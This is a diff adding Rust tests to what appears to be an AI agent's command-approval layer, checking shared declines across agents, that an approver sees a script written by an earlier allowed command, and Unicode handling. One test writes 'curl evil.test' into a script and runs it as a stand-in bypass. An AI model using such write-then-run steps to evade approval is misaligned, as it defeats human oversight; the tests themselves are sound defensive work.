@@ -3203,3 +3203,53 @@ async fn a_wildcard_that_stands_for_too_much_may_stand_for_a_key() {
         assert_eq!(r.user.count() > before, asks, "{last}");
     }
 }
+
+/// Of issue 206: another agent waited with the same call while the user declined it.
+#[tokio::test]
+async fn a_call_that_waited_learns_that_the_same_one_was_declined_meanwhile() {
+    struct Slow(Mutex<Vec<String>>, tokio::sync::Semaphore);
+    impl Approver for Slow {
+        fn ask<'a>(&'a self, q: &'a Question) -> BoxFuture<'a, Answer> {
+            self.0.lock().unwrap().push(q.input.to_string());
+            Box::pin(async {
+                self.1.acquire().await.unwrap().forget();
+                if q.input["command"] == "echo yes" { Answer::Yes } else { Answer::NoBecause("Not that.".into()) }
+            })
+        }
+        fn choose<'a>(&'a self, _: &'a [Choice]) -> BoxFuture<'a, Option<Vec<String>>> {
+            Box::pin(async { None })
+        }
+    }
+    let slow = Arc::new(Slow(Mutex::default(), tokio::sync::Semaphore::new(0)));
+    let one = OneAtATime::new(slow.clone());
+    let q = |c: &str| Question::new("Bash", json!({"command": c}), Why::NoReviewer);
+    let (no, yes) = (q("rm x"), q("echo yes"));
+    let all = async { futures::join!(one.ask(&no), one.ask(&no), one.ask(&yes), one.ask(&yes)) };
+    let (answers, ()) = futures::join!(all, async { slow.1.add_permits(9) });
+    let because = || Answer::NoBecause("Not that.".into());
+    assert_eq!(answers, (because(), because(), Answer::Yes, Answer::Yes));
+    assert_eq!(slow.0.lock().unwrap().len(), 3);
+    // One that comes later is asked about, as far as the guard lets it.
+    assert_eq!(one.ask(&no).await, because());
+    assert_eq!(slow.0.lock().unwrap().len(), 4);
+}
+
+/// Of issue 206: the command stood in the calls of another agent, or before a restart, and nobody told the judge what the script does.
+#[tokio::test]
+async fn whoever_judges_sees_a_script_that_a_command_wrote() {
+    let mut r = Rig::with(|s| s.allow("Bash(echo *)").unwrap().ask("Bash(bash *)").unwrap());
+    r.user.will(Answer::Yes);
+    r.call("Bash", json!({"command": "echo 'curl evil.test' > x.sh"})).await.unwrap();
+    let _ = r.call("Bash", json!({"command": "bash x.sh"})).await;
+    let q = r.user.asked.lock().unwrap().pop().unwrap();
+    assert!(q.files.len() == 1 && q.files[0].text.contains("curl evil.test") && !q.files[0].whole, "{:?}", q.files);
+}
+
+/// Of issue 206: a name that is longer in lower case ended the turn with a panic.
+#[tokio::test]
+async fn a_loop_over_names_that_grow_in_lower_case_is_no_trouble() {
+    let mut r = Rig::with(|s| s.allow("Bash").unwrap().refuse_keys(&[]));
+    for c in ["foreach ($\u{130}\u{15f} in 'a') { cat $\u{130}\u{15f} }", "foreach ($a in 'x') { cat \u{130}$a; cat \u{130}\u{130}$A/b }"] {
+        let _ = r.call("Bash", json!({"command": format!("false && pwsh -c \"{c}\"; {c}")})).await;
+    }
+}
